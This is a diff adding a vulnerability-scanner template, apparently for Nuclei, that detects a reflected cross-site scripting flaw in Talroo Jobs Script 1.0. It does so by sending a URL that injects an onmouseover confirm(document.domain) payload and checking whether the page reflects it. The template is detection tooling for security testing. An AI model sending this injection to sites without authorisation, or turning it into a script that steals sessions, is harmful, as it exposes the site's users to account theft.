@@ -1,0 +1,31 @@
+id: talroo-jobs-xss
+name: Talroo Jobs Script 1.0 - Cross-Site Scripting
+author: r3Y3r53
+severity: medium
+description: The attacker can send to victim a link containing a malicious URL in an email or instant message can perform a wide variety of actions, such as stealing the victim's session token or login credentials.
+tags:
+- packetstorm
+- xss
+- unauth
+- talroo
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/173043/Talroo-Jobs-Script-1.0-Cross-Site-Scripting.html
+- https://www.exploitalert.com/view-details.html?id=39619
+- https://www.netartmedia.net/talroo-jobs
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?page=jobs&category=1&lrw3e%22onmouseover=%22confirm(document.domain)%22style=%22position:absolute%3bwidth:100%25%3bheight:100%25%3btop:0%3bleft:0%3b%22k1n44=1
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(body, "Talroo Jobs") && contains(body, "confirm(document.domain)")
+    - contains(content_type, "text/html")
